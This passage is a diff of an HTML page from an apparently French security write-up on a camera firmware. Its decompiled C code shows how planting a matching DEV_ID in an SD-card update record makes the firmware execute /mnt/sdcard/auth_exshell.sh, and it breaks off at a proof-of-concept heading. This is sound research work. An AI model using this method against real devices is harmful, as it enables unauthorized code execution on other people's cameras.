+</span></span><span style="display:flex"><span>            <span style="color:#8b949e;font-style:italic">// On entre ici puisque qu&#39;on veut forcer le firmware à écrire DEV_ID dedans.
+</span></span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>            local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">local_updater</span>(<span style="color:#a5d6ff">1</span>);
+</span></span><span style="display:flex"><span>            <span style="color:#8b949e;font-style:italic">/*
+</span></span></span><span style="display:flex"><span><span style="color:#8b949e;font-style:italic">             * local_updater(1) va :
+</span></span></span><span style="display:flex"><span><span style="color:#8b949e;font-style:italic">             *  - lire /mnt/mtd/mvconf/patchmanage.conf
+</span></span></span><span style="display:flex"><span><span style="color:#8b949e;font-style:italic">             *  - lancer une tentative de mise à jour depuis la carte SD
+</span></span></span><span style="display:flex"><span><span style="color:#8b949e;font-style:italic">             *  - supprimer /mnt/sdcard/local_update.conf si /mnt/sdcard/patch_reuse n&#39;existe pas
+</span></span></span><span style="display:flex"><span><span style="color:#8b949e;font-style:italic">             */</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>            <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">!=</span> <span style="color:#a5d6ff">10</span>) <span style="color:#8b949e;font-style:italic">// != 10 → le code a exécuté une tentative d&#39;update
+</span></span></span><span style="display:flex"><span>            {
+</span></span><span style="display:flex"><span>                ...
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>                local_c <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#a5d6ff">1</span>);
+</span></span><span style="display:flex"><span>                <span style="color:#8b949e;font-style:italic">// Force l&#39;écriture du DEV_ID dans le champ &#34;last_id&#34; de &#34;/mnt/sdcard/update_record&#34;
+</span></span></span><span style="display:flex"><span>                ...
+</span></span><span style="display:flex"><span>            }
+</span></span><span style="display:flex"><span>        }
+</span></span><span style="display:flex"><span>        <span style="color:#ff7b72">else</span>
+</span></span><span style="display:flex"><span>        {
+</span></span><span style="display:flex"><span>            local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">access</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>, <span style="color:#a5d6ff">0</span>);
+</span></span><span style="display:flex"><span>            <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>            {
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>                <span style="color:#d2a8ff;font-weight:bold">system</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>);<span style="color:#8b949e;font-style:italic">// &lt;-- objectif final
+</span></span></span><span style="display:flex"><span>            }
+</span></span><span style="display:flex"><span>        }
+</span></span><span style="display:flex"><span>    }
+</span></span><span style="display:flex"><span>    ...
+</span></span><span style="display:flex"><span>}
 </span></span></code></pre></div><p>L&rsquo;exploitation est donc en deux étapes :</p>
 <p><img src="/images/camera/exploit_sdcard.svg" alt=""></p>
 <p><strong>1) Forcer le firmware à appeler <code>was_update_patch_had_already_used(1)</code></strong></p>
@@ -567,24 +567,24 @@ last_id=ABCDEF123456
 <li><code>strcmp()</code> retourne 0 → la fonction retourne 1</li>
 </ul>
 <p>On entre donc dans le else :</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-c" data-lang="c"><span style="display:flex;"><span>...
-</span></span><span style="display:flex;"><span>        local_c <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#a5d6ff">0</span>);
-</span></span><span style="display:flex;"><span>        <span style="color:#8b949e;font-style:italic">// Cette fois retourne 1 : last_id == DEV_ID
-</span></span></span><span style="display:flex;"><span>        <span style="color:#ff7b72">if</span> (local_c <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>        {
-</span></span><span style="display:flex;"><span>            <span style="color:#8b949e;font-style:italic">// On n&#39;entre PAS ici...
-</span></span></span><span style="display:flex;"><span>        }
-</span></span><span style="display:flex;"><span>        <span style="color:#ff7b72">else</span>
-</span></span><span style="display:flex;"><span>        { <span style="color:#8b949e;font-style:italic">// On entre ici
-</span></span></span><span style="display:flex;"><span>            local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">access</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>, <span style="color:#a5d6ff">0</span>);
-</span></span><span style="display:flex;"><span>            <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>            {
-</span></span><span style="display:flex;"><span>                <span style="color:#d2a8ff;font-weight:bold">system</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>);<span style="color:#8b949e;font-style:italic">// &lt;-- objectif final
-</span></span></span><span style="display:flex;"><span>            }
-</span></span><span style="display:flex;"><span>        }
-</span></span><span style="display:flex;"><span>    }
-</span></span><span style="display:flex;"><span>    ...
-</span></span><span style="display:flex;"><span>}
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;tab-size:4;-webkit-text-size-adjust:none"><code class="language-c" data-lang="c"><span style="display:flex"><span>...
+</span></span><span style="display:flex"><span>        local_c <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#a5d6ff">0</span>);
+</span></span><span style="display:flex"><span>        <span style="color:#8b949e;font-style:italic">// Cette fois retourne 1 : last_id == DEV_ID
+</span></span></span><span style="display:flex"><span>        <span style="color:#ff7b72">if</span> (local_c <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>        {
+</span></span><span style="display:flex"><span>            <span style="color:#8b949e;font-style:italic">// On n&#39;entre PAS ici...
+</span></span></span><span style="display:flex"><span>        }
+</span></span><span style="display:flex"><span>        <span style="color:#ff7b72">else</span>
+</span></span><span style="display:flex"><span>        { <span style="color:#8b949e;font-style:italic">// On entre ici
+</span></span></span><span style="display:flex"><span>            local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">access</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>, <span style="color:#a5d6ff">0</span>);
+</span></span><span style="display:flex"><span>            <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>            {
+</span></span><span style="display:flex"><span>                <span style="color:#d2a8ff;font-weight:bold">system</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>);<span style="color:#8b949e;font-style:italic">// &lt;-- objectif final
+</span></span></span><span style="display:flex"><span>            }
+</span></span><span style="display:flex"><span>        }
+</span></span><span style="display:flex"><span>    }
+</span></span><span style="display:flex"><span>    ...
+</span></span><span style="display:flex"><span>}
 </span></span></code></pre></div><p>Le script <code>/mnt/sdcard/auth_exshell.sh</code> est ensuite exécuté !!!</p>
 <h4 id="poc">
   POC
